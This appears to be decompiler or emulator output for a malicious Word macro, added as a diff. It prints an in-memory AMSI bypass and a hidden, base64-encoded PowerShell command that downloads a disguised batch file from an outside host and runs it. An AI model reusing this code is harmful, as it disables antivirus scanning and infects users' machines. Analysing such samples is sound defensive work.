@@ -1,0 +1,213 @@
+PCODE:project                                    , Decode          , project=1 source=9404cbeacd30e170fe03bfdeb54663cb1439ccf73309e172e11349aa64fdbd00
+PCODE:ThisDocument                              , Decode          , compiled_size=797, body_size=14, lines=1, instructions=1
+PCODE:NewMacros                                 , Decode          , compiled_size=14260, body_size=3590, lines=240, instructions=542
+PCODE:NewMacros:13                              , Decompiled      , Type PROCESS_INFORMATION
+PCODE:NewMacros:14                              , Declaration     , hProcess As Long
+PCODE:NewMacros:15                              , Declaration     , hThread As Long
+PCODE:NewMacros:16                              , Declaration     , dwProcessId As Long
+PCODE:NewMacros:17                              , Declaration     , dwThreadId As Long
+PCODE:NewMacros:18                              , Decompiled      , EndType
+PCODE:NewMacros:20                              , Decompiled      , Type STARTUPINFO
+PCODE:NewMacros:21                              , Declaration     , cb As Long
+PCODE:NewMacros:22                              , Declaration     , lpReserved As String
+PCODE:NewMacros:23                              , Declaration     , lpDesktop As String
+PCODE:NewMacros:24                              , Declaration     , lpTitle As String
+PCODE:NewMacros:25                              , Declaration     , dwX As Long
+PCODE:NewMacros:26                              , Declaration     , dwY As Long
+PCODE:NewMacros:27                              , Declaration     , dwXSize As Long
+PCODE:NewMacros:28                              , Declaration     , dwYSize As Long
+PCODE:NewMacros:29                              , Declaration     , dwXCountChars As Long
+PCODE:NewMacros:30                              , Declaration     , dwYCountChars As Long
+PCODE:NewMacros:31                              , Declaration     , dwFillAttribute As Long
+PCODE:NewMacros:32                              , Declaration     , dwFlags As Long
+PCODE:NewMacros:33                              , Declaration     , wShowWindow As Integer
+PCODE:NewMacros:34                              , Declaration     , cbReserved2 As Integer
+PCODE:NewMacros:35                              , Declaration     , lpReserved2 As Long
+PCODE:NewMacros:36                              , Declaration     , hStdInput As Long
+PCODE:NewMacros:37                              , Declaration     , hStdOutput As Long
+PCODE:NewMacros:38                              , Declaration     , hStdError As Long
+PCODE:NewMacros:39                              , Decompiled      , EndType
+PCODE:NewMacros:41                              , Declaration     , CREATE_NO_WINDOW = 134217728
+PCODE:NewMacros:42                              , Declaration     , CREATE_NEW_CONSOLE = 16
+PCODE:NewMacros:46                              , Declaration     , AmsiDLL
+PCODE:NewMacros:48                              , Decompiled      , AmsiDLL = LoadLibrary(dll)
+PCODE:NewMacros:49                              , Decompiled      , LoadDll = GetProcAddress(AmsiDLL, func)
+PCODE:NewMacros:55                              , Declaration     , LeakedPipe As String
+PCODE:NewMacros:56                              , Declaration     , LeakedBolt
+PCODE:NewMacros:57                              , Declaration     , LeakedBolt2
+PCODE:NewMacros:59                              , Decompiled      , On Error Resume Next
+PCODE:NewMacros:61                              , Decompiled      , LeakedBolt2 = (LeakedBoltDll - LeakedBoltTraverse)
+PCODE:NewMacros:63                              , Declaration     , i As Integer
+PCODE:NewMacros:64                              , Decompiled      , For i = 0 To LeakedBoltTraverse
+PCODE:NewMacros:65                              , Decompiled      , Peek(LeakedBolt, byval(((LeakedBolt2 + i))), 1)
+PCODE:NewMacros:67                              , Decompiled      , If (LeakedBolt < 16) Then
+PCODE:NewMacros:68                              , Decompiled      , FixedByteString = ("0" & Hex(LeakedBolt))
+PCODE:NewMacros:69                              , Decompiled      , LeakedPipe = (LeakedPipe & FixedByteString)
+PCODE:NewMacros:70                              , Decompiled      , Else
+PCODE:NewMacros:71                              , Decompiled      , LeakedPipe = (LeakedPipe & Hex(LeakedBolt))
+PCODE:NewMacros:72                              , Decompiled      , End If
+PCODE:NewMacros:73                              , Decompiled      , Next
+PCODE:NewMacros:75                              , Decompiled      , GetTri = LeakedPipe
+PCODE:NewMacros:81                              , Declaration     , memOffset As Integer
+PCODE:NewMacros:83                              , Decompiled      , memOffset = (((InstructionInStringOffset - 1)) / 2)
+PCODE:NewMacros:84                              , Decompiled      , gregs100 = (((LeakedBoltDll - LeakedBoltTraverse)) + memOffset)
+PCODE:NewMacros:90                              , Declaration     , LeakedBoltDll
+PCODE:NewMacros:92                              , Declaration     , SBMB As String
+PCODE:NewMacros:93                              , Declaration     , SSMB As String
+PCODE:NewMacros:94                              , Declaration     , LeakedPipe As String
+PCODE:NewMacros:95                              , Declaration     , ASBPA
+PCODE:NewMacros:96                              , Declaration     , Gregs1
+PCODE:NewMacros:97                              , Declaration     , Gregs2 As Integer
+PCODE:NewMacros:99                              , Declaration     , InstructionInStringOffset As Integer
+PCODE:NewMacros:100                             , Declaration     , Success As Integer
+PCODE:NewMacros:102                             , Decompiled      , SBMB = "4C8BDC49895B08"
+PCODE:NewMacros:103                             , Decompiled      , SSMB = "4883EC384533DB"
+PCODE:NewMacros:104                             , Decompiled      , Gregs2 = 352
+PCODE:NewMacros:105                             , Decompiled      , Success = 0
+PCODE:NewMacros:107                             , Decompiled      , LeakedBoltDll = LoadDll("amsi.dll", "AmsiUacInitialize")
+PCODE:NewMacros:109                             , Decompiled      , LeakedPipe = GetTri(LeakedBoltDll, Gregs2)
+PCODE:NewMacros:111                             , Decompiled      , InstructionInStringOffset = InStr(LeakedPipe, SBMB)
+PCODE:NewMacros:112                             , Decompiled      , If (InstructionInStringOffset = 0) Then
+PCODE:NewMacros:113                             , Decompiled      , comment " MsgBox \"We didn\'t find the scanbuffer magicbytes :/\""
+PCODE:NewMacros:114                             , Decompiled      , Else
+PCODE:NewMacros:115                             , Decompiled      , ASBPA = gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+PCODE:NewMacros:117                             , Decompiled      , Result = VirtualProtect(byval(ASBPA), 32, 64, 0)
+PCODE:NewMacros:118                             , Decompiled      , ByteSwapper(byval(((ASBPA + 0))), 1, Val(("&H" & "90")))
+PCODE:NewMacros:119                             , Decompiled      , ByteSwapper(byval(((ASBPA + 1))), 1, Val(("&H" & "C3")))
+PCODE:NewMacros:120                             , Decompiled      , Success = (Success + 1)
+PCODE:NewMacros:121                             , Decompiled      , End If
+PCODE:NewMacros:124                             , Decompiled      , InstructionInStringOffset = InStr(LeakedPipe, SSMB)
+PCODE:NewMacros:125                             , Decompiled      , If (InstructionInStringOffset = 0) Then
+PCODE:NewMacros:126                             , Decompiled      , comment " MsgBox \"We didn\'t find the scanstring magicbytes :/\""
+PCODE:NewMacros:127                             , Decompiled      , Else
+PCODE:NewMacros:128                             , Decompiled      , Gregs1 = gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+PCODE:NewMacros:130                             , Decompiled      , Result = VirtualProtect(byval(Gregs1), 32, 64, 0)
+PCODE:NewMacros:131                             , Decompiled      , ByteSwapper(byval(((Gregs1 + 0))), 1, Val(("&H" & "90")))
+PCODE:NewMacros:132                             , Decompiled      , ByteSwapper(byval(((Gregs1 + 1))), 1, Val(("&H" & "C3")))
+PCODE:NewMacros:133                             , Decompiled      , Success = (Success + 1)
+PCODE:NewMacros:134                             , Decompiled      , End If
+PCODE:NewMacros:136                             , Decompiled      , If (Success = 2) Then
+PCODE:NewMacros:137                             , Decompiled      , CallHome()
+PCODE:NewMacros:138                             , Decompiled      , End If
+PCODE:NewMacros:144                             , Declaration     , LeakedBoltDll
+PCODE:NewMacros:146                             , Declaration     , SBMB As String
+PCODE:NewMacros:147                             , Declaration     , SSMB As String
+PCODE:NewMacros:148                             , Declaration     , LeakedPipe As String
+PCODE:NewMacros:149                             , Declaration     , ASBPA
+PCODE:NewMacros:150                             , Declaration     , Gregs1
+PCODE:NewMacros:151                             , Declaration     , Gregs2 As Integer
+PCODE:NewMacros:153                             , Declaration     , InstructionInStringOffset As Integer
+PCODE:NewMacros:154                             , Declaration     , Success As Integer
+PCODE:NewMacros:156                             , Decompiled      , SBMB = ("8B450C85" & "C0745A85DB")
+PCODE:NewMacros:157                             , Decompiled      , SSMB = ("8B550C85D" & "27434837D")
+PCODE:NewMacros:158                             , Decompiled      , Gregs2 = 300
+PCODE:NewMacros:159                             , Decompiled      , Success = 0
+PCODE:NewMacros:161                             , Decompiled      , LeakedBoltDll = LoadDll("amsi.dll", "AmsiUacInitialize")
+PCODE:NewMacros:163                             , Decompiled      , LeakedPipe = GetTri(LeakedBoltDll, Gregs2)
+PCODE:NewMacros:165                             , Decompiled      , InstructionInStringOffset = InStr(LeakedPipe, SBMB)
+PCODE:NewMacros:166                             , Decompiled      , If (InstructionInStringOffset = 0) Then
+PCODE:NewMacros:167                             , Decompiled      , comment " MsgBox \"We didn\'t find the scanbuffer magicbytes :/\""
+PCODE:NewMacros:168                             , Decompiled      , Else
+PCODE:NewMacros:169                             , Decompiled      , ASBPA = gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+PCODE:NewMacros:171                             , Decompiled      , Debug.Print Hex(ASBPA)
+PCODE:NewMacros:173                             , Decompiled      , Result = VirtualProtect(byval(ASBPA), 32, 64, 0)
+PCODE:NewMacros:174                             , Decompiled      , ByteSwapper(byval(((ASBPA + 0))), 1, Val(("&H" & "90")))
+PCODE:NewMacros:175                             , Decompiled      , ByteSwapper(byval(((ASBPA + 1))), 1, Val(("&H" & "31")))
+PCODE:NewMacros:176                             , Decompiled      , ByteSwapper(byval(((ASBPA + 2))), 1, Val(("&H" & "C0")))
+PCODE:NewMacros:177                             , Decompiled      , Success = (Success + 1)
+PCODE:NewMacros:178                             , Decompiled      , End If
+PCODE:NewMacros:180                             , Decompiled      , InstructionInStringOffset = InStr(LeakedPipe, SSMB)
+PCODE:NewMacros:181                             , Decompiled      , If (InstructionInStringOffset = 0) Then
+PCODE:NewMacros:182                             , Decompiled      , comment " MsgBox \"We didn\'t find the scanstring magicbytes :/\""
+PCODE:NewMacros:183                             , Decompiled      , Else
+PCODE:NewMacros:184                             , Decompiled      , Gregs1 = gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+PCODE:NewMacros:186                             , Decompiled      , Debug.Print Hex(Gregs1)
+PCODE:NewMacros:188                             , Decompiled      , Result = VirtualProtect(byval(Gregs1), 32, 64, 0)
+PCODE:NewMacros:189                             , Decompiled      , ByteSwapper(byval(((Gregs1 + 0))), 1, Val(("&H" & "90")))
+PCODE:NewMacros:190                             , Decompiled      , ByteSwapper(byval(((Gregs1 + 1))), 1, Val(("&H" & "31")))
+PCODE:NewMacros:191                             , Decompiled      , ByteSwapper(byval(((Gregs1 + 2))), 1, Val(("&H" & "D2")))
+PCODE:NewMacros:192                             , Decompiled      , Success = (Success + 1)
+PCODE:NewMacros:193                             , Decompiled      , End If
+PCODE:NewMacros:195                             , Decompiled      , If (Success = 2) Then
+PCODE:NewMacros:196                             , Decompiled      , CallHome()
+PCODE:NewMacros:197                             , Decompiled      , End If
+PCODE:NewMacros:203                             , Decompiled      , #If Win64 Then
+PCODE:NewMacros:204                             , Decompiled      , x64_off()
+PCODE:NewMacros:205                             , Decompiled      , #ElseIf Win32 Then
+PCODE:NewMacros:206                             , Decompiled      , x32_off()
+PCODE:NewMacros:207                             , Decompiled      , #End If
+PCODE:NewMacros:213                             , Declaration     , pInfo As PROCESS_INFORMATION
+PCODE:NewMacros:214                             , Declaration     , sInfo
+PCODE:NewMacros:215                             , Declaration     , sNull As String
+PCODE:NewMacros:216                             , Declaration     , lSuccess As Long
+PCODE:NewMacros:217                             , Declaration     , lRetValue As Long
+PCODE:NewMacros:218                             , Declaration     , tttt As String
+PCODE:NewMacros:219                             , Declaration     , rrr As String
+PCODE:NewMacros:220                             , Decompiled      , rrr = "wers"
+PCODE:NewMacros:221                             , Decompiled      , tttt = ((((("po" & rrr) & "hell -Windo") & "wStyle H") & "idden -comm") & "and \"$thing = \'JGZpbGVsb2NhdGUgPSAkZW52OkxPQ0FMQVBQREFUQSArICdcVGVtcFx0dHQuYmF0JzsgZnVuY3Rpb\';$glue = \'24gdG9tMSAoICR2YXIxLCAkdmFyMiApIHsgSW1wb3J0LU1vZHVsZSBCaXRzVHJhbnNmZXI7U3RhcnQtQml0c1RyYW5zZmVyIC1Tb3VyY2UgJHZhcjEgLURlc3RpbmF0aW9uICR2YXIyOyhOZXctT2Jq\';$panda = \'ZWN0IC1jb20gU2hlbGwuQXBwbGljYXRpb24pLlNoZWxsRXhlY3V0ZSgkdmFyMik7IH10b20xICdod\';$cat = \'HRwOi8vd3d3LmN5YmVybGVnYWwuY28udWsvZmlsZS9KYW1lc1R1Y2tlci5wZGYnICRmaWxlbG9j\';$test = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($thing + $glue + $panda + $cat + \'YXRlIAoK\'));Invoke-Expression -command $test;\"")
+PCODE:NewMacros:222                             , Decompiled      , lSuccess = CreateProcess(sNull, tttt, byval(0), byval(0), 1, CREATE_NEW_CONSOLE, byval(0), sNull, sInfo, pInfo)
+PCODE:NewMacros:224                             , Decompiled      , lRetValue = CloseHandle(pInfo.hThread)
+PCODE:NewMacros:225                             , Decompiled      , lRetValue = CloseHandle(pInfo.hProcess)
+PCODE:NewMacros:227                             , Decompiled      , Selection.Goto(What: wdGoToPage, Which: wdGoToRelative, Count: 9)
+PCODE:NewMacros:232                             , Decompiled      , TestOfficeVersion()
+PCODE:NewMacros:235                             , Decompiled      , TestOfficeVersion()
+PCODE:NewMacros:48                               , HostAction        , kernel32!LoadLibraryA(dll)
+PCODE:NewMacros:48                               , FullEvaluation    , AmsiDLL -> 1
+PCODE:NewMacros:49                               , FullEvaluation    , AmsiDLL -> 1
+PCODE:NewMacros:49                               , HostAction        , kernel32!GetProcAddress(1, func)
+PCODE:NewMacros:49                               , FullEvaluation    , LoadDll -> 4096
+PCODE:NewMacros:64                               , FullEvaluation    , i -> 0
+PCODE:NewMacros:65                               , HostAction        , msvcrt!memcpy(LeakedBolt, byval(((LeakedBolt2 + i))), 1)
+PCODE:NewMacros:68                               , PartialEvaluation , Hex(LeakedBolt)
+PCODE:NewMacros:71                               , PartialEvaluation , Hex(LeakedBolt)
+PCODE:NewMacros:107                              , CallEvaluation    , LoadDll("amsi.dll", "AmsiUacInitialize")
+PCODE:NewMacros:109                              , FullEvaluation    , Gregs2 -> 352
+PCODE:NewMacros:109                              , CallEvaluation    , GetTri(LeakedBoltDll, 352)
+PCODE:NewMacros:115                              , CallEvaluation    , gregs100(LeakedBoltDll, 352, InstructionInStringOffset)
+PCODE:NewMacros:117                              , HostAction        , kernel32!VirtualProtect(byval(ASBPA), 32, 64, 0)
+PCODE:NewMacros:117                              , FullEvaluation    , Result -> 1
+PCODE:NewMacros:118                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((ASBPA + 0))), 1, Val("&H90"))
+PCODE:NewMacros:119                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((ASBPA + 1))), 1, Val("&HC3"))
+PCODE:NewMacros:128                              , CallEvaluation    , gregs100(LeakedBoltDll, 352, InstructionInStringOffset)
+PCODE:NewMacros:130                              , HostAction        , kernel32!VirtualProtect(byval(Gregs1), 32, 64, 0)
+PCODE:NewMacros:130                              , FullEvaluation    , Result -> 1
+PCODE:NewMacros:131                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((Gregs1 + 0))), 1, Val("&H90"))
+PCODE:NewMacros:132                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((Gregs1 + 1))), 1, Val("&HC3"))
+PCODE:NewMacros:137                              , CallEvaluation    , CallHome()
+PCODE:NewMacros:161                              , CallEvaluation    , LoadDll("amsi.dll", "AmsiUacInitialize")
+PCODE:NewMacros:163                              , FullEvaluation    , Gregs2 -> 300
+PCODE:NewMacros:163                              , CallEvaluation    , GetTri(LeakedBoltDll, 300)
+PCODE:NewMacros:169                              , CallEvaluation    , gregs100(LeakedBoltDll, 300, InstructionInStringOffset)
+PCODE:NewMacros:173                              , HostAction        , kernel32!VirtualProtect(byval(ASBPA), 32, 64, 0)
+PCODE:NewMacros:173                              , FullEvaluation    , Result -> 1
+PCODE:NewMacros:174                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((ASBPA + 0))), 1, Val("&H90"))
+PCODE:NewMacros:175                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((ASBPA + 1))), 1, Val("&H31"))
+PCODE:NewMacros:176                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((ASBPA + 2))), 1, Val("&HC0"))
+PCODE:NewMacros:184                              , CallEvaluation    , gregs100(LeakedBoltDll, 300, InstructionInStringOffset)
+PCODE:NewMacros:188                              , HostAction        , kernel32!VirtualProtect(byval(Gregs1), 32, 64, 0)
+PCODE:NewMacros:188                              , FullEvaluation    , Result -> 1
+PCODE:NewMacros:189                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((Gregs1 + 0))), 1, Val("&H90"))
+PCODE:NewMacros:190                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((Gregs1 + 1))), 1, Val("&H31"))
+PCODE:NewMacros:191                              , HostAction        , kernel32.dll!RtlFillMemory(byval(((Gregs1 + 2))), 1, Val("&HD2"))
+PCODE:NewMacros:196                              , CallEvaluation    , CallHome()
+PCODE:NewMacros:204                              , CallEvaluation    , x64_off()
+PCODE:NewMacros:206                              , CallEvaluation    , x32_off()
+PCODE:NewMacros:222                              , StringValue       , tttt -> "powershell -WindowStyle Hidden -command \"$thing = \'JGZpbGVsb2NhdGUgPSAkZW52OkxPQ0FMQVBQREFUQSArICdcVGVtcFx0dHQuYmF0JzsgZnVuY3Rpb\';$glue = \'24gdG9tMSAoICR2YXIxLCAkdmFyMiApIHsgSW1wb3J0LU1vZHVsZSBCaXRzVHJhbnNmZXI7U3RhcnQtQml0c1RyYW5zZmVyIC1Tb3VyY2UgJHZhcjEgLURlc3RpbmF0aW9uICR2YXIyOyhOZXctT2Jq\';$panda = \'ZWN0IC1jb20gU2hlbGwuQXBwbGljYXRpb24pLlNoZWxsRXhlY3V0ZSgkdmFyMik7IH10b20xICdod\';$cat = \'HRwOi8vd3d3LmN5YmVybGVnYWwuY28udWsvZmlsZS9KYW1lc1R1Y2tlci5wZGYnICRmaWxlbG9j\';$test = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($thing + $glue + $panda + $cat + \'YXRlIAoK\'));Invoke-Expression -command $test;\""
+PCODE:NewMacros:222                              , HostAction        , kernel32!CreateProcessA(sNull, "powershell -WindowStyle Hidden -command \"\"$thing = \'JGZpbGVsb2NhdGUgPSAkZW52OkxPQ0FMQVBQREFUQSArICdcVGVtcFx0dHQuYmF0JzsgZnVuY3Rpb\';$glue = \'24gdG9tMSAoICR2YXIxLCAkdmFyMiApIHsgSW1wb3J0LU1vZHVsZSBCaXRzVHJhbnNmZXI7U3RhcnQtQml0c1RyYW5zZmVyIC1Tb3VyY2UgJHZhcjEgLURlc3RpbmF0aW9uICR2YXIyOyhOZXctT2Jq\';$panda = \'ZWN0IC1jb20gU2hlbGwuQXBwbGljYXRpb24pLlNoZWxsRXhlY3V0ZSgkdmFyMik7IH10b20xICdod\';$cat = \'HRwOi8vd3d3LmN5YmVybGVnYWwuY28udWsvZmlsZS9KYW1lc1R1Y2tlci5wZGYnICRmaWxlbG9j\';$test = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($thing + $glue + $panda + $cat + \'YXRlIAoK\'));Invoke-Expression -command $test;\"\"", 0, 0, 1, CREATE_NEW_CONSOLE, 0, sNull, sInfo, pInfo)
+PCODE:NewMacros:222                              , FullEvaluation    , pInfo.hProcess -> 1
+PCODE:NewMacros:222                              , FullEvaluation    , pInfo.hThread -> 1
+PCODE:NewMacros:222                              , FullEvaluation    , pInfo.dwProcessId -> 1
+PCODE:NewMacros:222                              , FullEvaluation    , pInfo.dwThreadId -> 1
+PCODE:NewMacros:222                              , FullEvaluation    , lSuccess -> 1
+PCODE:NewMacros:224                              , HostAction        , kernel32!CloseHandle(1)
+PCODE:NewMacros:224                              , FullEvaluation    , lRetValue -> 1
+PCODE:NewMacros:225                              , HostAction        , kernel32!CloseHandle(1)
+PCODE:NewMacros:225                              , FullEvaluation    , lRetValue -> 1
+PCODE:NewMacros:227                              , HostAction        , Selection.Goto(What: wdGoToPage, Which: wdGoToRelative, Count: 9)
+PCODE:NewMacros:232                              , CallEvaluation    , TestOfficeVersion()
+PCODE:NewMacros:235                              , CallEvaluation    , TestOfficeVersion()
+PCODE:UserForm1                                 , Decode          , compiled_size=1499, body_size=46, lines=7, instructions=4
+PCODE:UserForm1:Frame1_Click:0                  , Decompiled      , Sub Frame1_Click
+PCODE:UserForm1:Frame1_Click:2                  , Decompiled      , End Sub
+PCODE:UserForm1:Label1_Click:4                  , Decompiled      , Sub Label1_Click
+PCODE:UserForm1:Label1_Click:6                  , Decompiled      , End Sub
